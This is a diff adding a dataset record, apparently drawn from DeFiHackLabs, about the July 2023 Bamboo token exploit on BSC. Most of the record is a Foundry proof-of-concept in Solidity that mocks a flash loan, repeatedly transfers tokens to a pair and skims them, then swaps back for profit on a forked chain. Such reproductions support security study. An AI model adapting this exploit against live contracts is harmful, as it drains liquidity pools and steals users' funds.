@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230701_bamboo",
+  "slug": "bamboo_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Bamboo",
+  "attack_date": "2023-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xed56784bc8f2c036f6b0d8e04cb83c253e4a6a94",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~200BNB\n// Attacker : 0x00703face6621bd207d3b4ac9867058190c0bb09\n// Attack Contract : 0xcdf0eb202cfd1f502f3fdca9006a4b5729aadebc\n// Vulnerable Contract : 0xed56784bc8f2c036f6b0d8e04cb83c253e4a6a94\n// Attack Tx : https://explorer.phalcon.xyz/tx/bsc/0x88a6c2c3ce86d4e0b1356861b749175884293f4302dbfdbfb16a5e373ab58a10\n// Block: 29668034\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xed56784bc8f2c036f6b0d8e04cb83c253e4a6a94\n\n// @Analysis\n// Post-mortem : https://twitter.com/Phalcon_xyz/status/1676220090142916611\n\n// @POC Author : https://twitter.com/eugenioclrc\n\ncontract BambooTest is Test {\n    IERC20 wbnb = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 bamboo = IERC20(0xED56784bC8F2C036f6b0D8E04Cb83C253e4a6A94);\n\n    IPancakePair wbnbBambooPair = IPancakePair(0x0557713d02A15a69Dea5DD4116047e50F521C1b1);\n    IPancakeRouter router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IUniswapV2Factory factory = IUniswapV2Factory(0xcA143Ce32Fe78f1f7019d7d551a6402fC5350c73);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 29_668_034);\n\n        vm.label(address(wbnb), \"WBNB\");\n        vm.label(address(bamboo), \"BAMBOO\");\n        vm.label(address(router), \"PancakeRouter\");\n    }\n\n    function toEth(\n        uint256 _wei\n    ) internal returns (string memory) {\n        string memory eth = vm.toString(_wei / 1 ether);\n        string memory decs = vm.toString(_wei % 1 ether);\n\n        string memory result = string.concat(string.concat(eth, \".\"), decs);\n\n        return result;\n    }\n\n    function testExploit() public {\n        // get a flash loan (lets mock it out)\n        deal(address(wbnb), address(this), 4000 ether);\n\n        console.log(\"start balance after flashloan\", toEth(wbnb.balanceOf(address(this))));\n\n        uint256 bambooBalance = bamboo.balanceOf(address(wbnbBambooPair));\n\n        address[] memory path;\n        path = new address[](2);\n        path[0] = address(wbnb);\n        path[1] = address(bamboo);\n        uint256[] memory amounts = router.getAmountsIn(bambooBalance * 9 / 10, path);\n\n        wbnb.approve(address(router), type(uint256).max);\n        router.swapExactTokensForTokens(amounts[1], 0, path, address(this), block.timestamp);\n\n        uint256 max = 10_000;\n        for (uint256 i; i < max; ++i) {\n            bamboo.transfer(address(wbnbBambooPair), 1_343_870_967_101_818_317);\n            wbnbBambooPair.skim(address(this));\n        }\n\n        path[0] = address(bamboo);\n        path[1] = address(wbnb);\n        bamboo.approve(address(router), type(uint256).max);\n\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            bamboo.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n\n        console.log(\"profit after return flashloan\", toEth(wbnb.balanceOf(address(this)) - 4000 ether));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-07/Bamboo_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1676220090142916611"
+    ]
+  }
+}
